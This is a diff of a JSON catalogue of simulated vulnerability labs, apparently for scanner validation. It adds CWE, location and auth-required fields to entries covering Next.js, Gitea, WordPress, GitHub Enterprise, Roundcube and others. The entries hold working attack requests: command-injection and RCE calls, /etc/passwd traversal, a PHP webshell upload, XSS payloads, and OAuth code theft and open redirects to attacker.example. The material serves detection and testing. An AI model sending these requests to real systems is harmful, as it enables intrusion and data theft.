@@ -11,7 +11,6 @@
         "nextjs"
       ],
       "cve": "CVE-2026-126187",
-      "cwe": "CWE-502",
       "cvss": {
         "score": 9.5,
         "severity": "critical",
@@ -44,10 +43,13 @@
       {
         "id": "rsc_flight_typedarray_overread",
         "name": "React Flight typed-array over-read via use cache (unauthenticated)",
+        "cwe": "CWE-502",
         "description": "A single unauthenticated GET with an `annotation` query value drives the\nvulnerable `use cache` function to transport two large typed-array views that\nshare one ArrayBuffer. On a vulnerable build the second view flushes 0 bytes\nwhile its length header still claims the full size, so the React Flight decoder\nover-reads and the server render fails (\"Connection closed\" / React error\nboundary) -> the typed-array summary never renders. A patched build copies the\npartial views (view.slice()) and renders the summary cleanly. The differential\n(summary absent on vulnerable, present on patched) is the detection signal.\n",
         "endpoint": "/",
         "method": "GET",
         "param": "annotation",
+        "location": "query",
+        "auth_required": false,
         "request": "GET /?annotation=dGVzdGluZ3Rlc3Q= HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: text/html\n\n...React error boundary (digest); the typed-array summary (block0\":8192) is absent...\n"
       }
@@ -87,7 +89,6 @@
         "ruflo"
       ],
       "cve": "CVE-2026-59726",
-      "cwe": "CWE-78",
       "cvss": {
         "score": "10.0",
         "severity": "critical",
@@ -121,10 +122,13 @@
       {
         "id": "mcp_terminal_execute_rce",
         "name": "Unauthenticated RCE via MCP terminal_execute on POST /mcp",
+        "cwe": "CWE-78",
         "description": "POST /mcp accepts JSON-RPC tools/call with no authentication and routes the call to\nexecuteTool without the autopilot-only blocklist, so terminal_execute reaches the ruflo\nbackend and runs an arbitrary OS command.\n",
         "endpoint": "/mcp",
         "method": "POST",
         "param": "command",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /mcp HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\"jsonrpc\":\"2.0\",\"id\":1,\"method\":\"tools/call\",\"params\":{\"name\":\"ruflo__terminal_execute\",\"arguments\":{\"command\":\"id\"}}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n{\"jsonrpc\":\"2.0\",\"id\":1,\"result\":{\"content\":[{\"type\":\"text\",\"text\":\"uid=1000(node) gid=1000(node)\"}]}}\n"
       }
@@ -166,7 +170,6 @@
         "gitea"
       ],
       "cve": "CVE-2026-117635",
-      "cwe": "CWE-284",
       "cvss": {
         "score": "8.1",
         "severity": "high",
@@ -198,18 +201,23 @@
       {
         "id": "public_only_admin_bypass",
         "name": "Public-only token reaches private orgs via /api/v1/admin/orgs",
+        "cwe": "CWE-284",
         "description": "The public-only restriction is enforced on /api/v1/orgs/{org} (403) but not on\nthe admin route group, so the same token lists all organizations including private\nones through /api/v1/admin/orgs.\n",
         "endpoint": "/api/v1/admin/orgs",
         "method": "GET",
+        "auth_required": true,
         "request": "GET /api/v1/admin/orgs?limit=50 HTTP/1.1\nHost: {{Hostname}}\nAuthorization: token PUBLIC_ONLY_WRITE_ADMIN_TOKEN\nAccept: application/json\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n[{\"id\":2,\"name\":\"secretorg\",\"full_name\":\"\",\"visibility\":\"private\"}]\n"
       },
       {
         "id": "public_only_control_refusal",
         "name": "Control: public-only token refused on normal org route",
+        "cwe": "CWE-284",
         "description": "On a normal route the public-only restriction is correctly enforced, returning\n403 with the scope-limited message. This confirms the token is genuinely\npublic-only and isolates the admin-route bypass.\n",
         "endpoint": "/api/v1/orgs/secretorg",
         "method": "GET",
+        "auth_required": true,
+        "vulnerable": false,
         "request": "GET /api/v1/orgs/secretorg HTTP/1.1\nHost: {{Hostname}}\nAuthorization: token PUBLIC_ONLY_WRITE_ADMIN_TOKEN\nAccept: application/json\n",
         "response": "HTTP/1.1 403 Forbidden\nContent-Type: application/json\n\n{\"message\":\"token scope is limited to public orgs\"}\n"
       }
@@ -253,7 +261,6 @@
         "wordpress"
       ],
       "cve": "CVE-2026-87902",
-      "cwe": "CWE-98",
       "cvss": {
         "score": 9.2,
         "severity": "critical",
@@ -286,10 +293,13 @@
       {
         "id": "page_template_lfi",
         "name": "Local PHP file inclusion via pagename traversal",
+        "cwe": "CWE-98",
         "description": "A double-encoded traversal in the pagename query variable escapes the theme's\npage-templates/ directory and reaches the WordPress root, so wp-links-opml.php\nis included and returns its OPML document instead of the normal page body.\n",
         "endpoint": "/",
         "method": "POST",
         "param": "pagename",
+        "location": "query",
+        "auth_required": false,
         "request": "POST /?page_id=4&pagename=templates%252F%252E%252E%252F%252E%252E%252F%252E%252E%252F%252E%252E%252Fwp-links-opml HTTP/1.1\nHost: {{Hostname}}\nContent-Length: 0\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: text/xml; charset=UTF-8\n"
       }
@@ -330,7 +340,6 @@
         "postiz"
       ],
       "cve": "CVE-2026-34577",
-      "cwe": "CWE-918",
       "cvss": {
         "score": 8.6,
         "severity": "high",
@@ -360,10 +369,13 @@
       {
         "id": "public_stream_ssrf",
         "name": "Unauthenticated SSRF via url parameter of /api/public/stream",
+        "cwe": "CWE-918",
         "description": "The url parameter is passed to fetch() after only checking that it ends with\n\"mp4\". Appending ?x=.mp4 (or a #.mp4 fragment, which fetch() drops) satisfies\nthe check while the server requests an arbitrary internal address. The upstream\nbody and content type are streamed back to the caller. In the lab this reads a\nfile from a container that is only reachable on the internal Docker network.\n",
         "endpoint": "/api/public/stream",
         "method": "GET",
         "param": "url",
+        "location": "query",
+        "auth_required": false,
         "request": "GET /api/public/stream?url=http://internal-canary/secret.txt?x=.mp4 HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: text/plain\n\nVT{postiz-ssrf-internal-only}\n"
       }
@@ -427,10 +439,8 @@
       {
         "id": "musl_password_auth_bypass",
         "name": "Password auth bypass for '*' accounts on musl OpenSSH",
+        "auth_required": false,
         "description": "Over one SSH connection, send a throwaway wrong password, then a password of 257+ bytes.\nFor an account whose shadow field is exactly \"*\" (for example the key-only user alice),\nthe second attempt succeeds and a shell is granted. The protocol-level exchange is shown\nbelow; see poc/attack.sh in the upstream repo for the exact SSH_ASKPASS sequence.\n",
-        "endpoint": "/",
-        "method": "GET",
-        "param": "password",
         "request": "SSH-2.0 password authentication to {{Hostname}}:22\nssh -o PreferredAuthentications=password -o PubkeyAuthentication=no \\\n    -o NumberOfPasswordPrompts=3 alice@{{Hostname}}\nprompt 1: \"wrong\"                 (any short value; expected to fail)\nprompt 2: \"AAAA... (300 bytes)\"   (257+ bytes; authenticates)\n",
         "response": "Permission denied, please try again.\nuid=1000(alice) gid=1000(alice) groups=1000(alice)\n"
       }
@@ -499,6 +509,8 @@
         "endpoint": "/api/ping",
         "method": "GET",
         "param": "host",
+        "location": "query",
+        "auth_required": false,
         "request": "GET /api/ping?host=127.0.0.1%3Bid HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"result\":\"PING 127.0.0.1 ...\\nuid=0(root) gid=0(root) ...\",\"command\":\"ping -c 1 127.0.0.1;id\"}\n"
       },
@@ -509,6 +521,8 @@
         "endpoint": "/api/view",
         "method": "GET",
         "param": "file",
+        "location": "query",
+        "auth_required": false,
         "request": "GET /api/view?file=..%2F..%2Fetc%2Fpasswd HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: text/html; charset=utf-8\n\nroot:x:0:0:root:/root:/bin/sh\n"
       },
@@ -519,6 +533,8 @@
         "endpoint": "/api/upload",
         "method": "POST",
         "param": "path",
+        "location": "query",
+        "auth_required": false,
         "request": "POST /api/upload?path=/tmp/vtprobe/ HTTP/1.1\nHost: {{Hostname}}\nContent-Type: multipart/form-data; boundary=vtbnd\n\n--vtbnd\nContent-Disposition: form-data; name=\"file\"; filename=\"vtprobe.txt\"\nContent-Type: text/plain\n\nVT_UPLOAD_PROBE\n--vtbnd--\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"message\":\"File uploaded\",\"path\":\"/tmp/vtprobe/vtprobe.txt\",\"originalName\":\"vtprobe.txt\",\"size\":15}\n"
       },
@@ -528,6 +544,7 @@
         "description": "Any user record can be read by id without a session, including the plain-text password.\n",
         "endpoint": "/api/user/1",
         "method": "GET",
+        "auth_required": false,
         "request": "GET /api/user/1 HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"id\":1,\"username\":\"admin\",\"password\":\"admin123\",\"role\":\"admin\",\"email\":\"admin@test.com\"}\n"
       },
@@ -538,6 +555,8 @@
         "endpoint": "/api/admin/users",
         "method": "GET",
         "param": "isAdmin",
+        "location": "cookie",
+        "auth_required": false,
         "request": "GET /api/admin/users HTTP/1.1\nHost: {{Hostname}}\nCookie: isAdmin=true\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"users\":[{\"id\":1,\"username\":\"admin\",\"password\":\"admin123\",...}],\"passwords\":[\"admin123\",\"password\"]}\n"
       },
@@ -548,6 +567,8 @@
         "endpoint": "/api/user/update",
         "method": "POST",
         "param": "role",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /api/user/update HTTP/1.1\nHost: {{Hostname}}\nCookie: userId=2\nContent-Type: application/json\n\n{\"role\":\"admin\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"success\":true,\"user\":{\"id\":2,\"username\":\"user\",\"password\":\"password\",\"role\":\"admin\",\"email\":\"user@test.com\"}}\n"
       },
@@ -558,6 +579,8 @@
         "endpoint": "/api/posts",
         "method": "POST",
         "param": "content",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /api/posts HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\"title\":\"vt\",\"content\":\"<img src=x onerror=alert(document.domain)>\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"success\":true,\"post\":{\"id\":3,\"title\":\"vt\",\"content\":\"<img src=x onerror=alert(document.domain)>\",...}}\n"
       },
@@ -568,6 +591,8 @@
         "endpoint": "/api/admin/jwt-verify",
         "method": "GET",
         "param": "Authorization",
+        "location": "header",
+        "auth_required": false,
         "request": "GET /api/admin/jwt-verify HTTP/1.1\nHost: {{Hostname}}\nAuthorization: Bearer {{jwt_hs256_secret-key_role_admin}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"secret\":\"FLAG{JWT_MASTER_2024}\",\"decoded\":{\"username\":\"x\",\"role\":\"admin\"}}\n"
       },
@@ -578,6 +603,8 @@
         "endpoint": "/api/fetch",
         "method": "GET",
         "param": "url",
+        "location": "query",
+        "auth_required": false,
         "request": "GET /api/fetch?url=http%3A%2F%2F127.0.0.1%3A3001%2Fapi%2Fcache%3Fkey%3Dvtssrf HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"error\":\"response.headers.raw is not a function\",\"url\":\"http://127.0.0.1:3001/api/cache?key=vtssrf\"}\n"
       },
@@ -587,6 +614,7 @@
         "description": "/graphql has introspection and GraphiQL enabled, and the users query returns every\npassword without authentication.\n",
         "endpoint": "/graphql",
         "method": "POST",
+        "auth_required": false,
         "request": "POST /graphql HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\"query\":\"{ __schema { types { name } } users { username password } }\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"data\":{\"__schema\":{...},\"users\":[{\"username\":\"admin\",\"password\":\"admin123\"},...]}}\n"
       },
@@ -597,6 +625,8 @@
         "endpoint": "/api/reset-password",
         "method": "POST",
         "param": "Host",
+        "location": "header",
+        "auth_required": false,
         "request": "POST /api/reset-password HTTP/1.1\nHost: attacker.example\nContent-Type: application/json\n\n{\"email\":\"a@b.c\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"message\":\"Reset email sent\",\"debug\":{\"email\":\"a@b.c\",\"resetLink\":\"http://attacker.example/reset?token=...\",\"host\":\"attacker.example\"},...}\n"
       },
@@ -606,6 +636,7 @@
         "description": "/api/config returns a database password and API keys without authentication.\n",
         "endpoint": "/api/config",
         "method": "GET",
+        "auth_required": false,
         "request": "GET /api/config HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"db_host\":\"localhost\",\"db_user\":\"root\",\"db_pass\":\"SuperSecret123\",\"api_keys\":{...},...}\n"
       },
@@ -616,6 +647,8 @@
         "endpoint": "/api/merge",
         "method": "POST",
         "param": "settings",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /api/merge HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\"settings\":{\"__proto__\":{\"vtpolluted\":\"VT_PP_PROBE\"}}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"result\":{\"user\":{}},\"message\":\"Settings merged\"}\n"
       },
@@ -626,6 +659,8 @@
         "endpoint": "/api/user/delete",
         "method": "POST",
         "param": "userId",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /api/user/delete HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\"userId\":2}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"success\":true,\"message\":\"User 2 deleted\"}\n"
       }
@@ -695,6 +730,8 @@
         "endpoint": "/authorize",
         "method": "GET",
         "param": "redirect_uri",
+        "location": "query",
+        "auth_required": true,
         "request": "GET /authorize?client_id=task-app&response_type=code&scope=name%20email&prompt=none&state=s1&redirect_uri=http://attacker.example%23.localhost/oauth/x HTTP/1.1\nHost: {{Hostname}}\nCookie: oauth_session={{victim_oauth_session}}\n",
         "response": "HTTP/1.1 302 Found\nLocation: http://attacker.example/?code=eNS-l6KJrIlg-YdixslQiKZ-4w9b88Rs&state=s1#.localhost/oauth/x\n"
       },
@@ -705,6 +742,8 @@
         "endpoint": "/token",
         "method": "POST",
         "param": "redirect_uri",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /token HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/x-www-form-urlencoded\n\ncode={{stolen_code}}&client_id=task-app&client_secret=task-secret&redirect_uri=http://totally-different.example/\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"token\":\"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9...\"}\n"
       },
@@ -715,6 +754,8 @@
         "endpoint": "/api/tasks",
         "method": "GET",
         "param": "task_auth_token",
+        "location": "cookie",
+        "auth_required": false,
         "request": "GET /api/tasks HTTP/1.1\nHost: {{Hostname}}\nCookie: task_auth_token={{jwt_signed_with_dev-secret-change-me}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"tenant\":{\"name\":\"bob-corp\", ...},\"tasks\":[...]}\n"
       },
@@ -725,6 +766,8 @@
         "endpoint": "/oauth/login",
         "method": "GET",
         "param": "state",
+        "location": "query",
+        "auth_required": false,
         "request": "GET /oauth/login?code={{attacker_code}}&state=YXR0YWNrZXI= HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 302 Found\nLocation: /home\nSet-Cookie: task_auth_token=...; Path=/; HttpOnly; SameSite=Lax\n"
       },
@@ -735,6 +778,8 @@
         "endpoint": "/api/config/oauth",
         "method": "POST",
         "param": "oauthBaseUrl",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /api/config/oauth HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\n\n{\"oauthBaseUrl\":\"http://attacker.example:9999\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json; charset=utf-8\n\n{\"success\":true,\"clientId\":\"task-app\",\"oauthAuthorizeUrl\":\"http://attacker.example:9999/authorize?client_id=task-app&...\"}\n"
       },
@@ -745,6 +790,8 @@
         "endpoint": "/logout",
         "method": "GET",
         "param": "returnTo",
+        "location": "query",
+        "auth_required": false,
         "request": "GET /logout?returnTo=https://attacker.example/phish HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 302 Found\nLocation: https://attacker.example/phish\n"
       },
@@ -755,6 +802,8 @@
         "endpoint": "/login",
         "method": "POST",
         "param": "returnTo",
+        "location": "body",
+        "auth_required": true,
         "request": "POST /login HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/x-www-form-urlencoded\n\nemail={{email}}&password={{password}}&returnTo=https://attacker.example/after-login\n",
         "response": "HTTP/1.1 302 Found\nLocation: https://attacker.example/after-login\n"
       },
@@ -764,6 +813,7 @@
         "description": "The OAuth server and the tracker send Content-Security-Policy: frame-ancestors * and no\nX-Frame-Options, so the consent page can be framed for clickjacking.\n",
         "endpoint": "/authorize",
         "method": "GET",
+        "auth_required": false,
         "request": "GET /authorize HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 400 Bad Request\nContent-Security-Policy: frame-ancestors *\n"
       }
@@ -805,7 +855,6 @@
         "comfyui-manager"
       ],
       "cve": "CVE-2026-22777",
-      "cwe": "CWE-93",
       "cvss": {
         "score": 7.5,
         "severity": "high",
@@ -839,10 +888,13 @@
       {
         "id": "db_mode_crlf_injection",
         "name": "CRLF injection into config.ini via db_mode value",
+        "cwe": "CWE-93",
         "description": "The db_mode endpoint stores the value parameter in config.ini as-is. A URL-encoded\ncarriage return (%0D) ends the db_mode line, so the rest of the value is read back\nas a new key. Here it sets security_level = weak. The endpoint is served under\nboth /manager/db_mode and /api/manager/db_mode.\n",
         "endpoint": "/api/manager/db_mode",
         "method": "GET",
         "param": "value",
+        "location": "query",
+        "auth_required": false,
         "request": "GET /api/manager/db_mode?value=cache%0Dsecurity_level%20=%20weak HTTP/1.1\nHost: {{Hostname}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Length: 0\nServer: Python/3.13 aiohttp/3.13.3\n"
       },
@@ -852,6 +904,7 @@
         "description": "The injected key takes effect when the Manager reloads its configuration, which the\nunauthenticated reboot endpoint triggers. Before the injection, installing a custom\nnode from a git URL is refused with 403 {\"error\": \"security_level\"}. Afterwards the\nManager accepts the request and tries to install the given URL. Pointing it at an\nattacker-controlled repository runs that node's code on the server.\n",
         "endpoint": "/api/customnode/install/git_url",
         "method": "POST",
+        "auth_required": false,
         "request": "POST /api/customnode/install/git_url HTTP/1.1\nHost: {{Hostname}}\nContent-Type: text/plain\n\nfile:///nonexistent-vt-probe\n",
         "response": "HTTP/1.1 400 Bad Request\nContent-Length: 0\n"
       }
@@ -894,7 +947,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2026-88804",
-      "cwe": "CWE-79",
       "cvss": {
         "score": "9.4",
         "severity": "critical",
@@ -932,8 +984,10 @@
       {
         "id": "public_settings_method_override_write",
         "name": "Unauthenticated write to ui-pl via _method=PUT override on /v3/settings",
+        "cwe": "CWE-79",
         "endpoint": "/v3/settings/ui-pl?_method=PUT",
         "method": "GET",
+        "auth_required": false,
         "request": "GET /v3/settings/ui-pl?_method=PUT HTTP/1.1\nHost: {{Hostname}}\nContent-Type: multipart/form-data; boundary=----{{boundary}}\n\n------{{boundary}}\nContent-Disposition: form-data; name=\"value\"\n\n{{marker}}\n------{{boundary}}--\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n{\"id\":\"ui-pl\",\"value\":\"{{marker}}\",...}\n"
       }
@@ -975,7 +1029,6 @@
       ],
       "type": "CVE",
       "cve": "CVE-2026-96654",
-      "cwe": "CWE-84",
       "cvss": {
         "score": "6.5",
         "severity": "medium",
@@ -1011,8 +1064,10 @@
       {
         "id": "searchone_url_injection",
         "name": "Plex searchOne identifier URL injection via companion timeline subscribe",
+        "cwe": "CWE-84",
         "endpoint": "/player/timeline/subscribe",
         "method": "GET",
+        "auth_required": false,
         "request": "GET /player/timeline/subscribe?deviceClass=pc&protocolCapabilities=playback&protocolVersion=1&protocol=http%3A%2F%2F127.0.0.1%3A32400%2Fsystem%2Fagents%2Fz%2FsearchOne%3FmediaType%3D1%26lang%3Den%26identifier%3Dcom.plexapp.agents.thetvdb%252Ffunction%252FGetResultFromNetwork%253Furl%253Dhttp%253A%252F%252F{{interactsh-url}}%2523&port=1337&commandID=1&X-Plex-Target-Client-Identifier={{cid}} HTTP/1.1\nHost: {{Hostname}}\nX-Plex-Token: {{tok}}\nX-Plex-Client-Identifier: {{cid}}\nX-Plex-Platform: {{poc}}\nX-Plex-Platform-Version: 1\nX-Plex-Product: {{poc}}\nX-Plex-Version: 1\nX-Plex-Device: {{poc}}\nX-Plex-Device-Name: {{poc}}\nX-Plex-Model: {{poc}}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: text/xml;charset=utf-8\nContent-Length: 0\nX-Plex-Protocol: 1.0\n"
       }
@@ -1054,7 +1109,6 @@
       "type": "CVE",
       "simulated": true,
       "cve": "CVE-2026-57827",
-      "cwe": "CWE-434",
       "cvss": {
         "score": 9.8,
         "severity": "critical",
@@ -1092,13 +1146,12 @@
       {
         "id": "rsfiles-unauth-upload-rce",
         "name": "Unauthenticated File Upload via rsfiles.upload Task",
+        "cwe": "CWE-434",
         "endpoint": "/index.php",
         "method": "POST",
-        "param": "file (multipart)",
-        "authentication": {
-          "type": "none",
-          "required": false
-        },
+        "param": "file",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /index.php?option=com_rsfiles&task=rsfiles.upload HTTP/1.1\nHost: {{Hostname}}\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundary\n\n------WebKitFormBoundary\nContent-Disposition: form-data; name=\"file\"; filename=\"shell.php\"\nContent-Type: application/x-php\n\n<?php echo 'VULN-CVE-2026-57827'; ?>\n------WebKitFormBoundary--\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n{\"status\":\"success\",\"message\":\"File uploaded successfully\",\"url\":\"\\/downloads\\/shell.php\"}\n",
         "payloads": [
@@ -1134,9 +1187,12 @@
       {
         "id": "rsfiles-checkupload-bypass",
         "name": "Bypass Pre-Flight Check via Direct Upload",
+        "cwe": "CWE-434",
         "endpoint": "/index.php",
         "method": "POST",
-        "param": "file (multipart)",
+        "param": "file",
+        "location": "body",
+        "auth_required": false,
         "request": "POST /index.php?option=com_rsfiles&task=rsfiles.upload HTTP/1.1\nHost: {{Hostname}}\nContent-Type: multipart/form-data; boundary=----WebKitFormBoundary\n\n------WebKitFormBoundary\nContent-Disposition: form-data; name=\"file\"; filename=\"evil.php5\"\nContent-Type: application/x-php\n\n<?php echo shell_exec($_GET[\"e\"]); ?>\n------WebKitFormBoundary--\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n{\"status\":\"success\"}\n",
         "note": "Bypasses the rsfiles.checkupload allow-list by going directly to the\nwrite endpoint. PHP files with alternate extensions (.php5, .phtml, .shtml)\nmay also be executable depending on server configuration.\n"
@@ -1197,7 +1253,6 @@
         "github-enterprise-server"
       ],
       "cve": "CVE-2026-3854",
-      "cwe": "CWE-74",
       "cvss": {
         "score": 8.7,
         "severity": "critical",
@@ -1227,10 +1282,12 @@
       {
         "id": "x_stat_field_injection_rce",
         "name": "X-Stat field injection via unsanitized push-option semicolon leads to pre-receive hook RCE",
+        "cwe": "CWE-74",
         "description": "The /internal/git-receive endpoint (simulating babeld's push-option\nhandling) concatenates each push-option value into the X-Stat header\nwithout escaping ';'. Because ';' is also the field delimiter, a\nsingle push-option value can smuggle additional fields. Setting\nrails_env=development disables the hook sandbox; custom_hooks_dir and\nrepo_pre_receive_hooks are then used, unvalidated, to resolve and\nexecute a hook script as the service user.\n",
         "endpoint": "/internal/git-receive",
         "method": "POST",
         "param": "push_options",
+        "location": "body",
         "auth_required": true,
         "request": "POST /internal/git-receive HTTP/1.1\nHost: {{Hostname}}\nContent-Type: application/json\nAuthorization: Bearer demo-user-push-token-123\n\n{\"push_options\":[\"id=abc123;rails_env=development;custom_hooks_dir=/tmp/evil;repo_pre_receive_hooks=pwn.sh\"],\"hook_payload\":\"IyEvYmluL3NoCmVjaG8gVlRfMjAyNl8zODU0X1BXTkVEXyQoaWQgLXUpXyQod2hvYW1pKQo=\"}\n",
         "response": "HTTP/1.1 200 OK\nContent-Type: application/json\n\n{\"executed\":true,\"sandboxed\":false,\"resolved_hook_path\":\"/tmp/evil/pwn.sh\",\"output\":\"VT_2026_3854_PWNED_1500_gituser\\n\"}\n"
@@ -1238,7 +1295,12 @@
     ],
     "technical": "Vulnerable data flow (reproduced in app/app.py):\n\n1. build_x_stat(): \"user=demo;client=git/2.40.0\" plus, for every push\n   option, \";option=\" + value \u2014 the value is never checked for ';'.\n2. parse_fields(): splits the resulting string on ';' into key=value\n   pairs. An attacker's single push-option value such as\n   \"id=abc123;rails_env=development;custom_hooks_dir=/tmp/evil;\n   repo_pre_receive_hooks=pwn.sh\" therefore injects four extra fields\n   instead of the one intended.\n3. sandboxed = fields.get(\"rails_env\") != \"development\" \u2014 the injected\n   rails_env flips this to False, disabling the sandbox.\n4. hooks_dir defaults to /srv/hooks/safe, but when unsandboxed it is\n   replaced by the attacker-controlled custom_hooks_dir with no jail or\n   path canonicalization check (path traversal).\n5. hook_path = os.path.join(hooks_dir, hook_name) is written with the\n   attacker-supplied hook_payload and executed via `/bin/sh <hook_path>`\n   as the service account (gituser in the lab; the git service user on\n   real GHES).\n\nrepo_pre_receive_hooks carries its own path-traversal primitive\nindependent of custom_hooks_dir: rails_env=development plus\nrepo_pre_receive_hooks=../../../tmp/x.sh alone (no custom_hooks_dir at\nall) writes and executes the hook outside /srv/hooks/safe entirely,\nbecause hook_path is never canonicalized or jail-checked before use.\n\nAuthentication: the endpoint requires a valid push-access bearer token\n(Authorization: Bearer demo-user-push-token-123 in the lab), matching\nthe advisory's \"any authenticated user with push access\" prerequisite \u2014\nno elevated/admin privilege is needed.\n\nA single HTTP request (mirroring a single `git push -o ...`) is\nsufficient to go from field injection to command execution.\n\nSimulation fidelity (vs. the Wiz advisory):\nFaithfully reproduced: the root cause (push-option values copied into the\ninternal X-Stat header without escaping ';'), ';' acting as the field\ndelimiter and the resulting field injection, the three abused fields\n(rails_env=development disables the sandbox; custom_hooks_dir and\nrepo_pre_receive_hooks drive hook resolution), the \"authenticated user with\npush access\" prerequisite, a single request (one `git push -o`) being\nsufficient, and the published CVSS 8.7 / affected <= 3.19.1 / fixed-version\nset. Deliberately simplified, because GHES is closed-source and its binaries\ncannot be redistributed: the babeld -> gitrpcd trust chain is collapsed into a\nsingle Flask service; push options are labelled option=<value> rather than\npush_option_0/1...; the sandbox toggle keys on the exact advisory value\nrails_env=development; and repo_pre_receive_hooks writes-then-executes a hook\npayload instead of traversing to a pre-existing on-disk binary. The bug class\nand the end-to-end field-injection -> sandbox-bypass -> hook-RCE path are\nidentical.\n\nValidation (exercised live against this lab):\n- GET /                       -> banner \"GHES-sim internal relay ... build 3.19.1\"\n- POST with no / wrong token  -> 401 (a valid push credential is required)\n- Baseline, no ';' injection  -> sandboxed:true, executed:false; hook stays in /srv/hooks/safe\n- Field-injection exploit     -> sandboxed:false, executed:true; output \"VT_2026_3854_PWNED_1500_gituser\"\n- Path traversal on its own   -> repo_pre_receive_hooks=../../../tmp/x.sh resolves to /tmp/x.sh, escaping the safe dir\n- nuclei vt-2026-3854.nuclei.yaml -> critical match (2/2 requests)\n",
     "impact": "An authenticated attacker with push access to any repository can execute\narbitrary commands as the git service user. On real GitHub Enterprise\nServer this yields access to all repositories and secrets on the\ninstance; on GitHub.com, access to repositories on the shared storage\nnode was possible before the 6-hour patch.\n",
-    "remedy": "- Upgrade GitHub Enterprise Server to 3.14.24, 3.15.19, 3.16.15, 3.17.12,\n  3.18.6, or 3.19.3 or later.\n- Sanitize or reject ';' and other delimiter characters in any value copied\n  into an internal protocol header.\n- Never let externally influenced fields (rails_env, custom_hooks_dir,\n  repo_pre_receive_hooks) control sandbox state or hook resolution paths.\n- Canonicalize and jail-check any filesystem path built from request-derived\n  input before executing it.\n",
+    "remediation": [
+      "Upgrade GitHub Enterprise Server to 3.14.24, 3.15.19, 3.16.15, 3.17.12, 3.18.6, or 3.19.3 or later.",
+      "Sanitize or reject ';' and other delimiter characters in any value copied into an internal protocol header.",
+      "Never let externally influenced fields (rails_env, custom_hooks_dir, repo_pre_receive_hooks) control sandbox state or hook resolution paths.",
+      "Canonicalize and jail-check any filesystem path built from request-derived input before executing it."
+    ],
     "poc": {
       "nuclei": [
         "vt-2026-3854.nuclei.yaml"
@@ -1273,7 +1335,6 @@
         "roundcube-webmail"
       ],
       "cve": "CVE-2026-54433",
-      "cwe": "CWE-79",
       "cvss": {
         "score": 10.0,
         "severity": "critical",
@@ -1306,10 +1367,13 @@
       {
         "id": "plaintext_mailto_zeroclick_xss",
         "name": "Zero-click stored XSS via crafted mailto-like address in plain-text body",
+        "cwe": "CWE-79",
         "description": "An authenticated victim (victim@lab.local) has received a plain-text\nemail whose body is a single crafted pseudo mailto address:\n`a@a.co?]<img/src=\"x\"/onerror=alert(document.domain)>`. Simply opening\nthe message (GET /?_task=mail&_action=show) renders the trailing\n`<img ... onerror=...>` tag unescaped inside the message body,\nexecuting arbitrary JavaScript in the victim's session with no\nfurther interaction.\n",
         "endpoint": "/?_task=mail&_action=show",
         "method": "GET",
         "param": "_uid",
+        "location": "query",
+        "auth_required": true,
         "request": "GET /?_task=mail&_action=show&_mbox=INBOX&_uid=1&_extwin=1 HTTP/1.1\nHost: {{Hostname}}\nCookie: roundcube_sessid=<authenticated-session>\n",
